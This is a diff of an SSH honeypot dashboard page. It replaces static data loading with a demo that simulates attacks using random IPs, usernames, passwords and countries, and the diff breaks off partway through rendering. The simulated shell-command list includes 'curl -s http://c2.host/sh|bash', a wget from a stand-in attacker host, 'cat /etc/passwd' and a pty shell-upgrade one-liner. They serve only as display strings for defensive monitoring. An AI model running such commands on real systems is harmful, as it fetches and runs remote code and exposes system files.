@@ -3,316 +3,331 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Honeypot Security Dashboard (Static)</title>
-  <meta name="description" content="Static snapshot of the Honeypot dashboard for GitHub Pages.">
+  <title>Honeypot Security Dashboard — Live Demo</title>
+  <meta name="description" content="SSH Honeypot Security Monitoring Tool — interactive demo dashboard.">
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
   <script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.1/dist/chart.umd.min.js"></script>
-
   <style>
-    /* Styles are identical to original dashboard template (trimmed for brevity) */
     :root{--bg:#060b14;--bg2:#0c1524;--surface:#0f1e30;--surface2:#162436;--border:#1e3450;--border2:#254060;--text:#dce8f8;--text-muted:#5a7a9a;--text-dim:#3d5a78;--accent:#38bdf8;--accent-glow:rgba(56,189,248,.18);--danger:#f87171;--danger-glow:rgba(248,113,113,.15);--success:#34d399;--success-glow:rgba(52,211,153,.15);--warning:#fbbf24;--warning-glow:rgba(251,191,36,.15);--purple:#a78bfa;--purple-glow:rgba(167,139,250,.15);--radius:10px;--radius-lg:16px;--shadow:0 4px 24px rgba(0,0,0,.4)}
     *,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
     body{font-family:'Inter',system-ui,sans-serif;background:var(--bg);color:var(--text);line-height:1.55;min-height:100vh;overflow-x:hidden}
-    header{position:sticky;top:0;z-index:100;background:rgba(9,18,30,.85);backdrop-filter:blur(16px);-webkit-backdrop-filter:blur(16px);border-bottom:1px solid var(--border);padding:.9rem 2rem;display:flex;justify-content:space-between;align-items:center;gap:1rem}
-    .brand{display:flex;align-items:center;gap:.75rem}.brand-icon{width:36px;height:36px;background:linear-gradient(135deg,#38bdf8 0%,#a78bfa 100%);border-radius:8px;display:flex;align-items:center;justify-content:center;font-size:1.1rem;box-shadow:0 0 16px rgba(56,189,248,.35);flex-shrink:0}.brand-text{font-size:1.05rem;font-weight:700;letter-spacing:-.01em}.brand-text span{color:var(--accent)}
-    .header-right{display:flex;align-items:center;gap:1.25rem}.live-pill{display:flex;align-items:center;gap:.45rem;background:rgba(52,211,153,.1);border:1px solid rgba(52,211,153,.25);border-radius:20px;padding:.3rem .75rem;font-size:.72rem;font-weight:600;color:var(--success);text-transform:uppercase;letter-spacing:.08em}.pulse-dot{width:7px;height:7px;background:var(--success);border-radius:50%;animation:pulse-anim 2s ease-in-out infinite}@keyframes pulse-anim{0%,100%{box-shadow:0 0 0 0 rgba(52,211,153,.5)}50%{box-shadow:0 0 0 5px rgba(52,211,153,0)}}
-    .refresh-info{color:var(--text-muted);font-size:.8rem}#lastUpdate{color:var(--accent)}main{position:relative;z-index:1;padding:1.75rem 2rem;max-width:1500px;margin:0 auto}
-    .stats-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(190px,1fr));gap:1rem}.stat-card{background:var(--surface);border:1px solid var(--border);border-radius:var(--radius-lg);padding:1.35rem 1.5rem;position:relative;overflow:hidden;transition:transform .2s,border-color .2s,box-shadow .2s;cursor:default}
-    .stat-label{font-size:.72rem;font-weight:500;text-transform:uppercase;letter-spacing:.08em;color:var(--text-muted)}.stat-value{font-size:2.2rem;font-weight:800;line-height:1.1;margin-top:.3rem;font-variant-numeric:tabular-nums;letter-spacing:-.02em}
+    body::before{content:'';position:fixed;inset:0;background-image:linear-gradient(rgba(56,189,248,.025) 1px,transparent 1px),linear-gradient(90deg,rgba(56,189,248,.025) 1px,transparent 1px);background-size:40px 40px;pointer-events:none;z-index:0}
+    ::-webkit-scrollbar{width:6px;height:6px}::-webkit-scrollbar-track{background:var(--bg2)}::-webkit-scrollbar-thumb{background:var(--border2);border-radius:3px}
+
+    .demo-banner{background:linear-gradient(135deg,rgba(251,191,36,.1),rgba(167,139,250,.1));border-bottom:1px solid rgba(251,191,36,.3);padding:.6rem 2rem;text-align:center;font-size:.8rem;color:var(--warning);letter-spacing:.02em;position:relative;z-index:200}
+    .demo-banner a{color:var(--accent);text-decoration:none;font-weight:600}
+    .demo-banner a:hover{text-decoration:underline}
+
+    header{position:sticky;top:0;z-index:100;background:rgba(9,18,30,.9);backdrop-filter:blur(16px);-webkit-backdrop-filter:blur(16px);border-bottom:1px solid var(--border);padding:.9rem 2rem;display:flex;justify-content:space-between;align-items:center;gap:1rem}
+    .brand{display:flex;align-items:center;gap:.75rem}
+    .brand-icon{width:36px;height:36px;background:linear-gradient(135deg,#38bdf8,#a78bfa);border-radius:8px;display:flex;align-items:center;justify-content:center;font-size:1.1rem;box-shadow:0 0 16px rgba(56,189,248,.35);flex-shrink:0}
+    .brand-text{font-size:1.05rem;font-weight:700;letter-spacing:-.01em}
+    .brand-text span{color:var(--accent)}
+    .header-right{display:flex;align-items:center;gap:1.25rem}
+    .live-pill{display:flex;align-items:center;gap:.45rem;background:rgba(52,211,153,.1);border:1px solid rgba(52,211,153,.25);border-radius:20px;padding:.3rem .75rem;font-size:.72rem;font-weight:600;color:var(--success);text-transform:uppercase;letter-spacing:.08em}
+    .pulse-dot{width:7px;height:7px;background:var(--success);border-radius:50%;animation:pulse 2s ease-in-out infinite}
+    @keyframes pulse{0%,100%{box-shadow:0 0 0 0 rgba(52,211,153,.5)}50%{box-shadow:0 0 0 5px rgba(52,211,153,0)}}
+    .refresh-info{color:var(--text-muted);font-size:.8rem}
+    #lastUpdate{color:var(--accent)}
+
+    main{position:relative;z-index:1;padding:1.75rem 2rem;max-width:1500px;margin:0 auto}
+    .slabel{display:block;font-size:.7rem;font-weight:600;text-transform:uppercase;letter-spacing:.12em;color:var(--text-dim);margin-bottom:.75rem;margin-top:1.75rem}
+    .slabel:first-of-type{margin-top:0}
+
+    .stats-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(190px,1fr));gap:1rem}
+    .stat-card{background:var(--surface);border:1px solid var(--border);border-radius:var(--radius-lg);padding:1.35rem 1.5rem;position:relative;overflow:hidden;transition:transform .2s,box-shadow .2s;cursor:default}
+    .stat-card:hover{transform:translateY(-2px);box-shadow:var(--shadow)}
+    .stat-card::before{content:'';position:absolute;top:0;left:0;right:0;height:2px}
+    .stat-card::after{content:'';position:absolute;bottom:-20px;right:-20px;width:80px;height:80px;border-radius:50%;opacity:.25;filter:blur(20px)}
+    .stat-card.today::before{background:var(--warning);box-shadow:0 0 12px var(--warning)}.stat-card.today::after{background:var(--warning)}.stat-card.today .sv{color:var(--warning)}
+    .stat-card.total::before{background:var(--accent);box-shadow:0 0 12px var(--accent)}.stat-card.total::after{background:var(--accent)}.stat-card.total .sv{color:var(--accent)}
+    .stat-card.ips::before{background:var(--success);box-shadow:0 0 12px var(--success)}.stat-card.ips::after{background:var(--success)}.stat-card.ips .sv{color:var(--success)}
+    .stat-card.cmds::before{background:var(--purple);box-shadow:0 0 12px var(--purple)}.stat-card.cmds::after{background:var(--purple)}.stat-card.cmds .sv{color:var(--purple)}
+    .stat-card.sess::before{background:#fb923c;box-shadow:0 0 12px #fb923c}.stat-card.sess::after{background:#fb923c}.stat-card.sess .sv{color:#fb923c}
+    .sl{font-size:.72rem;font-weight:500;text-transform:uppercase;letter-spacing:.08em;color:var(--text-muted)}
+    .sv{font-size:2.2rem;font-weight:800;line-height:1.1;margin-top:.3rem;font-variant-numeric:tabular-nums;letter-spacing:-.02em}
+    .ss{font-size:.73rem;color:var(--text-muted);margin-top:.2rem}
+
+    .tl-card{background:var(--surface);border:1px solid var(--border);border-radius:var(--radius-lg);padding:1.25rem 1.5rem}
+    .ch{display:flex;justify-content:space-between;align-items:center;margin-bottom:1rem}
+    .ct{font-size:.82rem;font-weight:600;color:var(--text-muted);text-transform:uppercase;letter-spacing:.07em}
+    .cw{position:relative;height:180px}
+
+    .charts-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(300px,1fr));gap:1rem}
+    .chart-card{background:var(--surface);border:1px solid var(--border);border-radius:var(--radius-lg);padding:1.25rem;transition:border-color .2s}
+    .chart-card:hover{border-color:var(--border2)}
+    .chart-card .cw{height:220px}
+
+    .two-col{display:grid;grid-template-columns:1fr 1fr;gap:1rem}
+    @media(max-width:900px){.two-col{grid-template-columns:1fr}.charts-grid{grid-template-columns:1fr}}
+    @media(max-width:640px){header{padding:.75rem 1rem}main{padding:1rem}.stats-grid{grid-template-columns:1fr 1fr}}
+
     .table-card{background:var(--surface);border:1px solid var(--border);border-radius:var(--radius-lg);overflow:hidden;display:flex;flex-direction:column}
-    .table-scroll{overflow-x:auto;overflow-y:auto;max-height:380px;flex:1}
+    .table-card .ch{padding:.9rem 1.25rem;border-bottom:1px solid var(--border);margin-bottom:0;flex-shrink:0}
+    .ts{overflow-x:auto;overflow-y:auto;max-height:380px;flex:1}
     table{width:100%;border-collapse:collapse;font-size:.82rem}
     th,td{padding:.6rem 1.1rem;text-align:left;border-bottom:1px solid var(--border)}
+    th{color:var(--text-muted);font-weight:500;font-size:.72rem;text-transform:uppercase;letter-spacing:.06em;position:sticky;top:0;background:var(--surface);z-index:2}
+    tr:last-child td{border-bottom:none}
+    tr{transition:background .15s}
+    tr:hover td{background:rgba(56,189,248,.05)}
+    .mono{font-family:'JetBrains Mono',Consolas,monospace;font-size:.78rem}
+    .pw{color:var(--danger)}.ip{color:var(--accent)}.cmd{color:var(--success)}
+    .badge{display:inline-block;padding:.15rem .5rem;border-radius:4px;font-size:.68rem;font-weight:600;text-transform:uppercase;letter-spacing:.06em}
+    .bd{background:var(--danger-glow);color:var(--danger);border:1px solid rgba(248,113,113,.3)}
+    .bw{background:var(--warning-glow);color:var(--warning);border:1px solid rgba(251,191,36,.3)}
+    .bs{background:var(--success-glow);color:var(--success);border:1px solid rgba(52,211,153,.3)}
+    .ba{background:var(--accent-glow);color:var(--accent);border:1px solid rgba(56,189,248,.3)}
+
+    .alert-item{display:flex;gap:.9rem;align-items:flex-start;padding:.75rem 1.25rem;border-bottom:1px solid var(--border);transition:background .15s}
+    .alert-item:last-child{border-bottom:none}
+    .alert-item:hover{background:rgba(248,113,113,.04)}
+    .ai{width:32px;height:32px;border-radius:8px;flex-shrink:0;display:flex;align-items:center;justify-content:center;font-size:.95rem;background:var(--danger-glow);border:1px solid rgba(248,113,113,.25)}
+    .ab{min-width:0;flex:1}
+    .aip{font-family:'JetBrains Mono',monospace;font-size:.8rem;color:var(--danger);font-weight:500}
+    .am{font-size:.73rem;color:var(--text-muted);margin-top:.1rem}
+
     footer{text-align:center;padding:2rem 1rem;color:var(--text-dim);font-size:.75rem;position:relative;z-index:1;border-top:1px solid var(--border);margin-top:1rem}
+    footer a{color:var(--accent);text-decoration:none}
+    footer a:hover{text-decoration:underline}
+    .mt{margin-top:1rem}
+    @keyframes slideIn{from{opacity:0;transform:translateX(-8px)}to{opacity:1;transform:none}}
+    .fnew td{animation:slideIn .4s ease}
   </style>
 </head>
 <body>
 
+<div class="demo-banner">
+  🎭 <strong>DEMO MODE</strong> — Simulated live data updating every 2 s. Deploy on a server to capture real SSH attacks.
+  &nbsp;·&nbsp;
+  <a href="https://github.com/sochindey7431/Honeypot-Security-Monitoring-Tool" target="_blank">⭐ View Source on GitHub</a>
+</div>
+
 <header>
   <div class="brand">
     <div class="brand-icon">🛡️</div>
-    <div>
-      <div class="brand-text"><span>Honeypot</span> Security Dashboard</div>
-    </div>
+    <div><div class="brand-text"><span>Honeypot</span> Security Dashboard</div></div>
   </div>
   <div class="header-right">
-    <div class="live-pill">
-      <span class="pulse-dot"></span>
-      Live
-    </div>
-    <div class="refresh-info">
-      Refresh every 30s &nbsp;·&nbsp; Last update: <span id="lastUpdate">—</span>
-    </div>
+    <div class="live-pill"><span class="pulse-dot"></span>Demo Live</div>
+    <div class="refresh-info">Simulating attacks &nbsp;·&nbsp; <span id="lastUpdate">—</span></div>
   </div>
 </header>
 
 <main>
-
-  <section-label>Overview</section-label>
+  <span class="slabel">Overview</span>
   <div class="stats-grid">
-    <div class="stat-card today">
-      <div class="stat-label">Attacks Today</div>
-      <div class="stat-value" id="statToday">—</div>
-      <div class="stat-sub">login attempts in 24 h</div>
-    </div>
-    <div class="stat-card total">
-      <div class="stat-label">Total Attempts</div>
-      <div class="stat-value" id="statTotal">—</div>
-      <div class="stat-sub">all-time captured</div>
-    </div>
-    <div class="stat-card ips">
-      <div class="stat-label">Unique IPs</div>
-      <div class="stat-value" id="statIps">—</div>
-      <div class="stat-sub">distinct attackers seen</div>
-    </div>
-    <div class="stat-card cmds">
-      <div class="stat-label">Commands Logged</div>
-      <div class="stat-value" id="statCommands">—</div>
-      <div class="stat-sub">shell interactions</div>
-    </div>
-    <div class="stat-card sessions">
-      <div class="stat-label">Sessions</div>
-      <div class="stat-value" id="statSessions">—</div>
-      <div class="stat-sub">shell sessions opened</div>
-    </div>
+    <div class="stat-card today"><div class="sl">Attacks Today</div><div class="sv" id="s1">0</div><div class="ss">login attempts in 24 h</div></div>
+    <div class="stat-card total"><div class="sl">Total Attempts</div><div class="sv" id="s2">0</div><div class="ss">all-time captured</div></div>
+    <div class="stat-card ips"><div class="sl">Unique IPs</div><div class="sv" id="s3">0</div><div class="ss">distinct attackers seen</div></div>
+    <div class="stat-card cmds"><div class="sl">Commands Logged</div><div class="sv" id="s4">0</div><div class="ss">shell interactions</div></div>
+    <div class="stat-card sess"><div class="sl">Sessions</div><div class="sv" id="s5">0</div><div class="ss">shell sessions opened</div></div>
   </div>
 
-  <section-label>Attack Volume — Last 24 Hours</section-label>
-  <div class="timeline-card">
-    <div class="chart-wrap">
-      <canvas id="chartTimeline"></canvas>
-    </div>
-  </div>
+  <span class="slabel">Attack Volume — Last 24 Hours</span>
+  <div class="tl-card"><div class="cw"><canvas id="cTL"></canvas></div></div>
 
-  <section-label>Top Attackers &amp; Credentials</section-label>
+  <span class="slabel">Top Attackers &amp; Credentials</span>
   <div class="charts-grid">
-    <div class="chart-card">
-      <div class="card-header">
-        <span class="card-title">Top Usernames</span>
-        <span class="badge badge-accent">attempts</span>
-      </div>
-      <div class="chart-wrap"><canvas id="chartUsernames"></canvas></div>
-    </div>
-    <div class="chart-card">
-      <div class="card-header">
-        <span class="card-title">Top Passwords</span>
-        <span class="badge badge-danger">captured</span>
-      </div>
-      <div class="chart-wrap"><canvas id="chartPasswords"></canvas></div>
-    </div>
-    <div class="chart-card">
-      <div class="card-header">
-        <span class="card-title">Top Attacker IPs</span>
-        <span class="badge badge-warning">hits</span>
-      </div>
-      <div class="chart-wrap"><canvas id="chartIps"></canvas></div>
-    </div>
-    <div class="chart-card">
-      <div class="card-header">
-        <span class="card-title">Top Countries</span>
-        <span class="badge badge-success">origins</span>
-      </div>
-      <div class="chart-wrap"><canvas id="chartCountries"></canvas></div>
-    </div>
+    <div class="chart-card"><div class="ch"><span class="ct">Top Usernames</span><span class="badge ba">attempts</span></div><div class="cw"><canvas id="cU"></canvas></div></div>
+    <div class="chart-card"><div class="ch"><span class="ct">Top Passwords</span><span class="badge bd">captured</span></div><div class="cw"><canvas id="cP"></canvas></div></div>
+    <div class="chart-card"><div class="ch"><span class="ct">Top Attacker IPs</span><span class="badge bw">hits</span></div><div class="cw"><canvas id="cI"></canvas></div></div>
+    <div class="chart-card"><div class="ch"><span class="ct">Top Countries</span><span class="badge bs">origins</span></div><div class="cw"><canvas id="cC"></canvas></div></div>
   </div>
 
-  <section-label>Live Activity &amp; Alerts</section-label>
+  <span class="slabel">Live Activity &amp; Alerts</span>
   <div class="two-col">
-
     <div class="table-card">
-      <div class="card-header">
-        <span class="card-title">⚡ Recent Login Attempts</span>
-      </div>
-      <div class="table-scroll">
-        <table>
-          <thead>
-            <tr>
-              <th>Time (UTC)</th>
-              <th>IP Address</th>
-              <th>Username</th>
-              <th>Password</th>
-              <th>Location</th>
-            </tr>
-          </thead>
-          <tbody id="recentTable"></tbody>
-        </table>
-      </div>
+      <div class="ch"><span class="ct">⚡ Recent Login Attempts</span></div>
+      <div class="ts"><table><thead><tr><th>Time (UTC)</th><th>IP Address</th><th>Username</th><th>Password</th><th>Location</th></tr></thead><tbody id="tA"></tbody></table></div>
     </div>
-
     <div class="table-card">
-      <div class="card-header">
-        <span class="card-title">🚨 Brute-Force Alerts</span>
-        <span class="badge badge-danger" id="alertCount">0</span>
-      </div>
-      <div id="alertList" class="alert-list">
-        <div class="alert-empty">No alerts yet — system is monitoring.</div>
-      </div>
+      <div class="ch"><span class="ct">🚨 Brute-Force Alerts</span><span class="badge bd" id="aC">0</span></div>
+      <div id="aL"><div style="padding:2rem;text-align:center;color:var(--text-dim);font-size:.85rem">Monitoring for brute-force patterns…</div></div>
     </div>
-
   </div>
 
-  <section-label>Shell Commands &amp; Geolocation</section-label>
+  <span class="slabel">Shell Commands &amp; Geolocation</span>
   <div class="two-col mt">
-
     <div class="table-card">
-      <div class="card-header">
-        <span class="card-title">💻 Recent Shell Commands</span>
-      </div>
-      <div class="table-scroll">
-        <table>
-          <thead>
-            <tr>
-              <th>Time (UTC)</th>
-              <th>IP Address</th>
-              <th>Command</th>
-            </tr>
-          </thead>
-          <tbody id="commandsTable"></tbody>
-        </table>
-      </div>
+      <div class="ch"><span class="ct">💻 Recent Shell Commands</span></div>
+      <div class="ts"><table><thead><tr><th>Time (UTC)</th><th>IP Address</th><th>Command</th></tr></thead><tbody id="tC"></tbody></table></div>
     </div>
-
     <div class="table-card">
-      <div class="card-header">
-        <span class="card-title">🌍 Geolocation Intelligence</span>
-      </div>
-      <div class="table-scroll">
-        <table>
-          <thead>
-            <tr>
-              <th>IP Address</th>
-              <th>Country</th>
-              <th>City</th>
-              <th>Attempts</th>
-            </tr>
-          </thead>
-          <tbody id="geoTable"></tbody>
-        </table>
-      </div>
+      <div class="ch"><span class="ct">🌍 Geolocation Intelligence</span></div>
+      <div class="ts"><table><thead><tr><th>IP Address</th><th>Country</th><th>City</th><th>Attempts</th></tr></thead><tbody id="tG"></tbody></table></div>
     </div>
-
   </div>
-
 </main>
 
 <footer>
   🛡️ Honeypot Security Monitoring Tool &nbsp;·&nbsp;
-  Defensive research only — run in isolated environments.
+  <a href="https://github.com/sochindey7431/Honeypot-Security-Monitoring-Tool" target="_blank">GitHub Repository</a>
+  &nbsp;·&nbsp; For defensive security research only.
 </footer>
 
 <script>
-  const REFRESH_MS = 30 * 1000;
+/* ── Demo simulation engine ────────────────────────────────────── */
+const UN=['root','admin','ubuntu','pi','user','test','oracle','postgres','git','debian','www-data','ec2-user','hadoop','ftpuser','deploy'];
+const PW=['123456','password','admin','root','1234','qwerty','letmein','welcome','admin123','Password1','abc123','changeme','monkey','dragon','pass@123'];
+const CO=['China','Russia','United States','Brazil','India','Germany','Netherlands','Vietnam','South Korea','Iran','Ukraine','Romania','Singapore','Turkey'];
+const CI=['Beijing','Moscow','New York','São Paulo','Mumbai','Frankfurt','Amsterdam','Hanoi','Seoul','Tehran','Kyiv','Bucharest','Singapore','Istanbul'];
+const CM=['whoami','ls -la','cat /etc/passwd','uname -a','ps aux','ifconfig','id','hostname','cat notes.txt','wget http://attacker.xyz/pl','curl -s http://c2.host/sh|bash','cd /tmp','cat app/config.yml','echo $HOME','python3 -c "import pty;pty.spawn(\'/bin/bash\')"'];
 
-  const GRID_COLOR   = 'rgba(30,52,80,.8)';
-  const TICK_COLOR   = '#5a7a9a';
-  const FONT_FAMILY  = "'Inter', system-ui, sans-serif";
+const ri=(a,b)=>Math.floor(Math.random()*(b-a+1))+a;
+const pick=a=>a[ri(0,a.length-1)];
+const rIp=()=>`${ri(1,254)}.${ri(0,255)}.${ri(0,255)}.${ri(1,254)}`;
+const now=()=>new Date().toISOString().replace('T',' ').slice(0,19);
+const esc=s=>String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
 
-  Chart.defaults.font.family  = FONT_FAMILY;
-  Chart.defaults.font.size    = 11;
-  Chart.defaults.color        = TICK_COLOR;
+const S={
+  total:ri(4800,6200), today:ri(380,720), cmds:ri(1800,3200), sess:ri(310,490),
+  ips:new Set(), ipC:{}, uC:{}, pC:{}, coC:{}, gC:{},
+  att:[], cmList:[], alerts:[],
+  tl:Array.from({length:24},()=>ri(20,280))
+};
 
-  const baseScales = { x: { ticks: { color: TICK_COLOR, maxRotation: 35 }, grid: { color: GRID_COLOR } }, y: { ticks: { color: TICK_COLOR }, grid: { color: GRID_COLOR }, beginAtZero: true } };
+/* Seed */
+for(let i=0;i<ri(160,220);i++){
+  const ip=rIp(), ci=ri(0,CO.length-1);
+  S.ips.add(ip);
+  S.ipC[ip]=(S.ipC[ip]||0)+ri(1,40);
+  S.uC[pick(UN)]=(S.uC[pick(UN)]||0)+ri(5,120);
+  S.pC[pick(PW)]=(S.pC[pick(PW)]||0)+ri(5,100);
+  S.coC[CO[ci]]=(S.coC[CO[ci]]||0)+ri(5,80);
+  const gk=`${ip}||${CO[ci]}||${CI[ci]}`;
+  S.gC[gk]=(S.gC[gk]||0)+ri(1,40);
+}
+UN.forEach(u=>{S.uC[u]=(S.uC[u]||0)+ri(10,200)});
+PW.forEach(p=>{S.pC[p]=(S.pC[p]||0)+ri(5,180)});
+for(let i=0;i<20;i++){
+  const ip=pick([...S.ips]), ci=ri(0,CO.length-1);
+  S.att.push({ts:now(),ip,u:pick(UN),p:pick(PW),co:CO[ci],ci2:CI[ci]});
+}
+for(let i=0;i<12;i++) S.cmList.push({ts:now(),ip:pick([...S.ips]),cmd:pick(CM)});
 
-  const charts = {};
+/* Charts */
+const GR='rgba(30,52,80,.8)', TK='#5a7a9a';
+Chart.defaults.font.family="'Inter',system-ui,sans-serif";
+Chart.defaults.font.size=11;
+Chart.defaults.color=TK;
+const TT={backgroundColor:'#0f1e30',borderColor:'#1e3450',borderWidth:1,titleColor:'#dce8f8',bodyColor:'#5a7a9a',cornerRadius:8};
+const BS={x:{ticks:{color:TK,maxRotation:35},grid:{color:GR}},y:{ticks:{color:TK},grid:{color:GR},beginAtZero:true}};
+const ch={};
 
-  function makeBar(id, labels, data, color, glowColor) {
-    const ctx = document.getElementById(id).getContext('2d');
-    if (charts[id]) charts[id].destroy();
+function bar(id,labels,data,bg,hov){
+  const ctx=document.getElementById(id).getContext('2d');
+  if(ch[id])ch[id].destroy();
+  ch[id]=new Chart(ctx,{type:'bar',data:{labels,datasets:[{data,backgroundColor:bg,borderRadius:5,borderSkipped:false,hoverBackgroundColor:hov}]},options:{responsive:true,maintainAspectRatio:false,plugins:{legend:{display:false},tooltip:TT},scales:BS,animation:{duration:600,easing:'easeOutQuart'}}});
+}
 
-    charts[id] = new Chart(ctx, {
-      type: 'bar',
-      data: { labels, datasets: [{ data, backgroundColor: color, borderRadius: 5, borderSkipped: false, hoverBackgroundColor: glowColor }] },
-      options: { responsive: true, maintainAspectRatio: false, plugins: { legend: { display: false }, tooltip: { backgroundColor: '#0f1e30', borderColor: '#1e3450', borderWidth: 1, titleColor: '#dce8f8', bodyColor: '#5a7a9a', cornerRadius: 8 } }, scales: baseScales, animation: { duration: 600, easing: 'easeOutQuart' } }
-    });
-  }
+function timeline(){
+  const ctx=document.getElementById('cTL').getContext('2d');
+  if(ch.tl)ch.tl.destroy();
+  const g=ctx.createLinearGradient(0,0,0,180);
+  g.addColorStop(0,'rgba(248,113,113,.35)');g.addColorStop(1,'rgba(248,113,113,0)');
+  const n=new Date();
+  const lbl=S.tl.map((_,i)=>{const h=new Date(n);h.setHours(h.getHours()-23+i,0,0,0);return h.toISOString().slice(11,16)});
+  ch.tl=new Chart(ctx,{type:'line',data:{labels:lbl,datasets:[{data:[...S.tl],fill:true,backgroundColor:g,borderColor:'#f87171',borderWidth:2,pointBackgroundColor:'#f87171',pointRadius:3,pointHoverRadius:6,tension:0.4}]},options:{responsive:true,maintainAspectRatio:false,plugins:{legend:{display:false},tooltip:{...TT,callbacks:{title:i=>i[0].label+' UTC',label:i=>` ${i.raw} attempt${i.raw!==1?'s':''}`}}},scales:{x:{ticks:{color:TK,maxTicksLimit:12,maxRotation:0},grid:{color:GR}},y:{ticks:{color:TK,precision:0},grid:{color:GR},beginAtZero:true}},animation:{duration:800,easing:'easeOutQuart'}}});
+}
 
-  function makeTimeline(labels, data) {
-    const ctx = document.getElementById('chartTimeline').getContext('2d');
-    if (charts['timeline']) charts['timeline'].destroy();
+function topN(obj,n){return Object.entries(obj).sort((a,b)=>b[1]-a[1]).slice(0,n)}
 
-    const gradient = ctx.createLinearGradient(0, 0, 0, 180);
-    gradient.addColorStop(0,   'rgba(248,113,113,.35)');
-    gradient.addColorStop(1,   'rgba(248,113,113,.0)');
+function anim(el,target){
+  const s=parseInt(el.dataset.v||'0',10); el.dataset.v=target;
+  if(s===target)return;
+  const steps=30,dur=600,d=(target-s)/steps;
+  let c=s,i=0;
+  const id=setInterval(()=>{i++;c+=d;el.textContent=Math.round(i<steps?c:target).toLocaleString();if(i>=steps)clearInterval(id)},dur/steps);
+}
 
-    charts['timeline'] = new Chart(ctx, {
-      type: 'line',
-      data: { labels, datasets: [{ data, fill: true, backgroundColor: gradient, borderColor: '#f87171', borderWidth: 2, pointBackgroundColor: '#f87171', pointRadius: 3, pointHoverRadius: 6, tension: 0.4 }] },
-      options: { responsive: true, maintainAspectRatio: false, plugins: { legend: { display: false }, tooltip: { backgroundColor: '#0f1e30', borderColor: '#1e3450', borderWidth: 1, titleColor: '#dce8f8', bodyColor: '#5a7a9a', cornerRadius: 8, callbacks: { title: (items) => items[0].label.slice(11, 16) + ' UTC', label:  (item) => ` ${item.raw} attempt${item.raw !== 1 ? 's' : ''}` } } }, scales: { x: { ticks: { color: TICK_COLOR, maxTicksLimit: 12, maxRotation: 0 }, grid: { color: GRID_COLOR } }, y: { ticks: { color: TICK_COLOR, precision: 0 }, grid: { color: GRID_COLOR }, beginAtZero: true } }, animation: { duration: 800, easing: 'easeOutQuart' } }
-    });
-  }
+function render(){
+  anim(document.getElementById('s1'),S.today);
+  anim(document.getElementById('s2'),S.total);
+  anim(document.getElementById('s3'),S.ips.size);
+  anim(document.getElementById('s4'),S.cmds);
+  anim(document.getElementById('s5'),S.sess);
 
-  function fmtTime(iso) { if (!iso) return '—'; return iso.replace('T', ' ').slice(0, 19); }
-  function timeAgo(iso) { if (!iso) return ''; const diff = Math.floor((Date.now() - new Date(iso).getTime()) / 1000); if (diff < 60) return `${diff}s ago`; if (diff < 3600) return `${Math.floor(diff/60)}m ago`; return `${Math.floor(diff/3600)}h ago`; }
-  function escHtml(str) { return String(str).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;'); }
-  function animateCount(el, target) { const start = parseInt(el.dataset.val || '0', 10); el.dataset.val = target; if (start === target) return; const dur = 600; const steps = 30; const delta = (target - start) / steps; let cur = start, step = 0; const id = setInterval(() => { step++; cur += delta; el.textContent = Math.round(step < steps ? cur : target).toLocaleString(); if (step >= steps) clearInterval(id); }, dur / steps); }
+  timeline();
 
-  async function loadDashboard() {
-    try {
-      const [stats, recent, users, passwords, ips, countries, geo, commands, alerts, timeline, sessionStats] =
-        await Promise.all([
-          fetch('./data/stats.json').then(r => r.json()),
-          fetch('./data/recent.json').then(r => r.json()),
-          fetch('./data/usernames.json').then(r => r.json()),
-          fetch('./data/passwords.json').then(r => r.json()),
-          fetch('./data/ips.json').then(r => r.json()),
-          fetch('./data/countries.json').then(r => r.json()),
-          fetch('./data/geo.json').then(r => r.json()),
-          fetch('./data/commands.json').then(r => r.json()),
-          fetch('./data/alerts.json').then(r => r.json()),
-          fetch('./data/timeline.json').then(r => r.json()),
-          fetch('./data/session-stats.json').then(r => r.json()),
-        ]);
+  const tU=topN(S.uC,10); bar('cU',tU.map(x=>x[0]),tU.map(x=>x[1]),'rgba(56,189,248,.7)','rgba(56,189,248,.95)');
+  const tP=topN(S.pC,10); bar('cP',tP.map(x=>x[0]),tP.map(x=>x[1]),'rgba(248,113,113,.7)','rgba(248,113,113,.95)');
+  const tI=topN(S.ipC,10);bar('cI',tI.map(x=>x[0]),tI.map(x=>x[1]),'rgba(251,191,36,.7)','rgba(251,191,36,.95)');
+  const tC=topN(S.coC,10);bar('cC',tC.map(x=>x[0]),tC.map(x=>x[1]),'rgba(52,211,153,.7)','rgba(52,211,153,.95)');
 
-      animateCount(document.getElementById('statToday'),    stats.today_attempts   ?? 0);
-      animateCount(document.getElementById('statTotal'),    stats.total_attempts   ?? 0);
-      animateCount(document.getElementById('statIps'),      stats.unique_ips       ?? 0);
-      animateCount(document.getElementById('statCommands'), stats.total_commands   ?? 0);
-      animateCount(document.getElementById('statSessions'), sessionStats.total_sessions ?? 0);
+  document.getElementById('tA').innerHTML=S.att.slice(0,20).map((r,i)=>`
+    <tr class="${i<2?'fnew':''}">
+      <td class="mono" style="color:var(--text-muted);font-size:.72rem">${esc(r.ts)}</td>
+      <td class="mono ip">${esc(r.ip)}</td>
+      <td class="mono" style="color:var(--accent)">${esc(r.u)}</td>
+      <td class="mono pw">${esc(r.p)}</td>
+      <td style="color:var(--text-muted);font-size:.78rem">${esc(r.ci2)}, ${esc(r.co)}</td>
+    </tr>`).join('');
 
-      const tlLabels = timeline.map(t => t.hour);
-      const tlData   = timeline.map(t => t.count);
-      makeTimeline(tlLabels, tlData);
+  document.getElementById('tC').innerHTML=S.cmList.slice(0,15).map((c,i)=>`
+    <tr class="${i<1?'fnew':''}">
+      <td class="mono" style="color:var(--text-muted);font-size:.72rem">${esc(c.ts)}</td>
+      <td class="mono ip">${esc(c.ip)}</td>
+      <td class="mono cmd">${esc(c.cmd)}</td>
+    </tr>`).join('');
 
